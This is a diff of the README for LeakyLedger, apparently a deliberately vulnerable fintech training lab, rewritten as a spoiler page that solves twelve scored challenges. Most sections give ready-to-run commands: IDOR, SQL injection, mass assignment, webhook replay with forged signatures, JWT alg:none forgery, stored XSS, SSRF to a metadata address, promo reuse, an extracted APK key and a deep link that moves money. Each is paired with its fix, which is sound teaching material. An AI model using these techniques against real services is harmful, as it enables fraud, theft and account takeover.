@@ -1,144 +1,220 @@
-# LeakyLedger — vulnerability write-ups
+# LeakyLedger: exploits and fixes
 
-Six deliberate flaws, each exploitable over HTTP against the running server and
-fixed in the `-hardened` build. Commands assume the vulnerable server at
-`http://127.0.0.1:9090` with `-webhook-secret whsec`. Log in as the demo user to
-get a token:
+> **Spoilers.** This page solves every challenge. If you came to play, close it
+> and open the [lab](https://leakyledger-lab.fly.dev) instead.
+
+Twelve deliberate flaws. Each one is exploitable against a running server, scored
+the moment it lands, and fixed in the `-hardened` build. The commands below work
+against the public lab or a local server; set `HOST` accordingly.
 
 ```bash
-TOK=$(curl -s -XPOST localhost:9090/api/login -d '{"email":"you@leakyledger.lab","password":"password"}' | jq -r .token)
+HOST=https://leakyledger-lab.fly.dev          # or http://127.0.0.1:9090
+
+# a sandbox of your own, and a token for its demo user
+T=$(curl -s -X POST $HOST/api/new | jq -r .tenant)
+B=$HOST/t/$T
+TOK=$(curl -s -X POST $B/api/login -d '{"email":"you@leakyledger.lab","password":"password"}' | jq -r .token)
+AUTH="Authorization: Bearer $TOK"
+
+# your score, at any time
+curl -s $B/api/game/challenges | jq '.progress | {score, solved}'
 ```
+
+Every sandbox is seeded with three accounts: `you@leakyledger.lab` (₦500),
+`victim@leakyledger.lab` (₦2,500,000) and `admin@leakyledger.lab`.
 
 ---
 
-## 1. Non-idempotent webhook → double credit (High)
+## 1. Peeping Tom: IDOR on receipts (20)
 
-**CWE-837 / API6.** The top-up webhook credits the wallet on *every* delivery and
-never records the payment reference, so one payment credited twice (or twenty
-times) pays out every time. This is the exact class [ExactChange](https://github.com/theGoodB0rg/exactchange)
-automates; here it is in a real app.
-
-**Reproduce** — deliver the same signed payment twice:
+**CWE-639, OWASP API1.** `GET /api/transactions/{id}` returns any receipt in the
+sandbox. The handler never checks that the row belongs to the caller.
 
 ```bash
+MINE=$(curl -s $B/api/transactions -H "$AUTH" | jq '.transactions[0].ID')
+curl -s $B/api/transactions/$((MINE-1)) -H "$AUTH"      # the victim's opening balance
+```
+
+In the apps this needs no tools: open one of your receipts and press
+**Previous**. **Fix:** the hardened handler returns 403 unless
+`txn.UserID == caller`.
+
+## 2. Quote Unquote: SQL injection (20)
+
+**CWE-89.** The search concatenates `ref` into the query.
+
+```bash
+curl -s "$B/api/search?ref='" -H "$AUTH"
+# {"detail":"SQL logic error: unrecognized token ...","error":"search failed"}
+```
+
+**Fix:** `SearchSafe` binds the value as a parameter.
+
+## 3. Too Much Information: verbose errors (15)
+
+**CWE-209.** Error responses include the internal `detail` (driver errors, parse
+errors). The SQL error above is the clearest example and scores this challenge
+too. **Fix:** hardened responses carry only the public message; the detail stays
+in the server log.
+
+## 4. Field Promotion: mass assignment (25)
+
+**CWE-915, OWASP API3.** Registration binds the whole JSON body, including fields
+the form never offers.
+
+```bash
+curl -s -X POST $B/api/register \
+  -d '{"email":"me@x.test","password":"pw","is_admin":true,"balance_kobo":900000000}'
+```
+
+**Fix:** the hardened handler ignores `is_admin` and `balance_kobo`.
+
+## 5. Daylight Robbery: non-idempotent webhook (30)
+
+**CWE-837.** The top-up webhook credits the wallet on every delivery and never
+records the payment reference, so one payment delivered twice pays twice. The
+lab publishes the webhook secret at `/api/_lab` so you can sign your own.
+
+```bash
+SECRET=$(curl -s $B/api/_lab | jq -r .webhook_secret)
 BODY='{"event":"charge.success","data":{"reference":"REF-1","amount":100000,"account":"you@leakyledger.lab","status":"success"}}'
-SIG=$(printf '%s' "$BODY" | openssl dgst -sha512 -hmac whsec | awk '{print $2}')
-curl -s -XPOST localhost:9090/webhook -H "X-Signature: $SIG" -d "$BODY"   # x2
-curl -s localhost:9090/api/wallet -H "Authorization: Bearer $TOK"
+SIG=$(printf '%s' "$BODY" | openssl dgst -sha512 -hmac "$SECRET" | awk '{print $2}')
+curl -s -X POST $B/webhook -H "X-Signature: $SIG" -d "$BODY"
+curl -s -X POST $B/webhook -H "X-Signature: $SIG" -d "$BODY"     # same payment again
+curl -s $B/api/wallet -H "$AUTH"                                 # 250000, should be 150000
 ```
 
-**Observed:** ₦500 start + one ₦1,000 top-up delivered twice → balance **250000**
-(should be 150000). **Fix:** `CreditIdempotent` inserts the reference and credits
-in one transaction — a duplicate reference credits nothing.
+**Fix:** `CreditIdempotent` inserts the reference and credits in one database
+transaction; a repeated reference credits nothing.
 
----
+## 6. Skeleton Key: JWT `alg: none` (30)
 
-## 2. IDOR / broken object level authorization (High)
-
-**CWE-639 / API1.** `GET /api/transactions/{id}` returns any transaction; the
-handler never checks the row belongs to the caller.
+**CWE-347.** The token verifier honours the `none` algorithm, so an unsigned
+token with any claims is accepted.
 
 ```bash
-curl -s localhost:9090/api/transactions/1 -H "Authorization: Bearer $TOK"
+b64() { printf '%s' "$1" | base64 | tr '+/' '-_' | tr -d '='; }
+FORGED="$(b64 '{"alg":"none","typ":"JWT"}').$(b64 "{\"sub\":1,\"admin\":true,\"tenant\":\"$T\",\"exp\":9999999999}")."
+curl -s $B/api/me -H "Authorization: Bearer $FORGED"
 ```
 
-**Observed:** the demo user (id 3) reads the **victim's** (UserID 2) ₦2,500,000
-opening credit. **Fix:** `if txn.UserID != caller { 403 }`.
+**Fix:** the hardened verifier accepts HS256 only.
 
----
+## 7. Crown Jewels: admin dump and flag (40)
 
-## 3. Mass assignment → self-grant admin + balance (High)
-
-**CWE-915 / API3.** Registration binds whatever JSON the client sends, including
-`is_admin` and `balance_kobo`.
+**CWE-285.** `GET /api/admin/users` trusts the token's `admin` claim instead of
+the account. With the forged token from the previous step it returns every
+account, and the admin's `Secret` is this sandbox's flag.
 
 ```bash
-curl -s -XPOST localhost:9090/api/register \
-  -d '{"email":"attacker@x.lab","password":"p","is_admin":true,"balance_kobo":99999900}'
+FLAG=$(curl -s $B/api/admin/users -H "Authorization: Bearer $FORGED" | jq -r '.users[] | select(.Secret != "") | .Secret')
+curl -s -X POST $B/api/game/flag -d "{\"challenge\":\"admin-flag\",\"flag\":\"$FLAG\"}"
 ```
 
-**Observed:** account created as **admin** with **₦999,999**. **Fix:** the
-hardened handler ignores privileged fields; only email + password are bound.
+**Fix:** authorisation reads `is_admin` from the database row of the caller.
 
----
+## 8. Persistent Pest: stored XSS (30)
 
-## 4. Error-based SQL injection (High)
-
-**CWE-89 / API8.** `GET /api/search?ref=` concatenates `ref` into the query. A
-quote breaks it and the driver error (plus a query fragment) is returned.
+**CWE-79.** Support messages are stored raw and rendered as HTML by both clients.
 
 ```bash
-curl -s "localhost:9090/api/search?ref=%27" -H "Authorization: Bearer $TOK"
+curl -s -X POST $B/api/support -H "$AUTH" -d '{"body":"<img src=x onerror=alert(document.domain)>"}'
 ```
 
-**Observed:** `500 {"detail":"SQL logic error: unrecognized token: \"'\n ORDER
-BY id DESC LIMIT 100\"", ...}`. From here, `UNION`-based extraction of
-`users.pass_hash` is possible. **Fix:** `SearchSafe` uses a parameterised query;
-input can never change the query's structure. (The lab's SQLite has
-`load_extension` disabled, so injection stays within the app's own data — it
-cannot reach the host.)
+Open **Support** and the script runs. The Android app renders the chat in a
+WebView with JavaScript on and a bridge object attached, so there the same
+payload can read the session token: `<img src=x onerror=alert(LeakyBridge.getToken())>`.
+**Fix:** the hardened server escapes the body before storing it.
 
----
+## 9. Inside Job: SSRF through the profile picture (35)
 
-## 5. Verbose error disclosure (Medium)
+**CWE-918.** The server "fetches" the picture URL you give it to verify it.
 
-**CWE-209.** Errors return internal detail to the caller — DB errors (see #4),
-and panics include the internal message. **Fix:** hardened mode returns a generic
-message and a status; detail is logged server-side only. Controlled by the same
-flag so you can diff the two responses.
-
----
-
-## 6. JWT `alg:none` accepted → forge admin (High)
-
-**CWE-347 / API2.** The token verifier honours `{"alg":"none"}` and skips the
-signature, so anyone forges a token with `admin:true`. `GET /api/admin/users`
-trusts that claim and also leaks every password hash.
-
-**Reproduce** — forge an unsigned admin token and call the admin endpoint:
-
-```python
-import base64, json, urllib.request
-b64 = lambda b: base64.urlsafe_b64encode(b).rstrip(b"=").decode()
-h = b64(b'{"alg":"none","typ":"JWT"}')
-p = b64(json.dumps({"sub":1,"admin":True,"exp":9999999999}).encode())
-tok = h + "." + p + "."
-req = urllib.request.Request("http://localhost:9090/api/admin/users",
-                             headers={"Authorization":"Bearer "+tok})
-print(urllib.request.urlopen(req).read().decode())
+```bash
+curl -s -X POST $B/api/profile -H "$AUTH" \
+  -d '{"display_name":"me","avatar":"http://169.254.169.254/latest/meta-data/"}'
 ```
 
-**Observed:** `200` with every user and their password hash. **Fix:** hardened
-mode rejects `alg:none`, and the admin gate trusts the **server's** record of
-`is_admin`, not the token's claim.
+The lab never makes the outbound request (that would turn a public demo into an
+open relay). It recognises loopback, private and metadata addresses and answers
+with what such a fetch would expose. **Fix:** the hardened build does not fetch
+at all; a real fix validates the resolved address against an allow-list.
+
+## 10. Double Dip: promo reuse (25)
+
+**CWE-841.** `WELCOME50` is "one per customer" but nothing records that it was
+claimed.
+
+```bash
+curl -s -X POST $B/api/promo -H "$AUTH" -d '{"code":"WELCOME50"}'
+curl -s -X POST $B/api/promo -H "$AUTH" -d '{"code":"WELCOME50"}'    # paid again
+```
+
+**Fix:** the hardened handler refuses a code the account has already redeemed.
+
+## 11. Baked In: a secret shipped in the APK (30, Android)
+
+**CWE-798.** The Android app carries an "app key" in `BuildConfig` and sends it
+on every request. A partner endpoint that the app never calls trusts that key
+alone.
+
+```bash
+unzip -p leakyledger.apk 'classes*.dex' | strings | grep ll_live_      # or open the APK in jadx
+curl -s $B/api/partner/config -H "X-App-Key: ll_live_7f3ac91b2e8d4a60"  # returns this sandbox's flag
+curl -s -X POST $B/api/game/flag -d '{"challenge":"apk-secret","flag":"FLAG{...}"}'
+```
+
+The key can also be read off the wire (the app allows cleartext and pins no
+certificate), or from the diagnostics screen left in the build: tap the version
+number under **More** seven times. **Fix:** a client cannot keep a secret. The
+hardened server removes the endpoint; real partner access needs server-side
+credentials.
+
+## 12. Link and Run: a deep link that moves money (30, Android)
+
+**CWE-939, CWE-926.** The app exports a browsable `leakyledger://pay` link and
+acts on it at once: no confirmation, no check of where the link came from. Any
+app or web page can make a signed-in user send money.
+
+```bash
+adb shell am start -a android.intent.action.VIEW \
+  -d "leakyledger://pay?to=victim@leakyledger.lab\&amount=100"
+```
+
+A link in a web page works the same way: `<a href="leakyledger://pay?to=...&amount=100">`.
+**Fix:** treat a payment link as a request to open a pre-filled confirmation
+screen, never as an instruction.
 
 ---
 
-## Mobile (Android client)
+## More to find in the Android app
 
-The companion app (`/android` — see its README) is a real client of this API and
-carries its own findings: an **extractable API base URL and embedded key**
-(recoverable with `jadx`), **no certificate pinning** (so its traffic is
-interceptable and replayable through a proxy, enabling the IDOR/BOLA attacks from
-the phone), and a **token stored in plaintext**. Those write-ups live with the
-Android module.
+Not scored, but real, and each is marked `VULN:` in the source:
 
----
+- **Session token in plain text.** `shared_prefs/session_v2.xml` holds the JWT
+  unencrypted, and `allowBackup="true"` lets it leave the device.
+- **Cleartext allowed, no certificate pinning.** The app's traffic can be read
+  and replayed through a proxy.
+- **Debug screen in the release build.** Seven taps on the version number.
+- **WebView with a JavaScript bridge** fed with untrusted HTML (see challenge 8).
 
-## Remediation summary
-
-Flip the server to the patched build and re-run every command above — each attack
-now fails:
+## The hardened build
 
 ```bash
 go run ./cmd/leakyledger -hardened
 ```
 
-| Flaw | Vulnerable | `-hardened` |
+Run the commands above against it and every one fails or scores nothing:
+
+| Challenge | Vulnerable | `-hardened` |
 |---|---|---|
-| Double-credit | 250000 | 150000 (credited once) |
-| IDOR | victim's txn | 403 |
-| Mass assignment | admin + ₦999,999 | ignored |
-| SQL injection | DB error leaked | parameterised, no leak |
-| Verbose errors | internals disclosed | generic message |
-| JWT alg:none | hashes dumped | 401 |
+| Peeping Tom | victim's receipt | 403 |
+| Quote Unquote, Too Much Information | SQL error in the response | empty result, generic errors |
+| Field Promotion | admin with a balance | ordinary user, ₦0 |
+| Daylight Robbery | 250000 | 150000, credited once |
+| Skeleton Key, Crown Jewels | forged token accepted | 401 |
+| Persistent Pest | script runs | body escaped |
+| Inside Job | internal target "reached" | nothing fetched |
+| Double Dip | paid every time | 409 on the second claim |
+| Baked In | flag returned | 404, endpoint gone |
+| Link and Run | scored | not scored; the flaw is in the client |
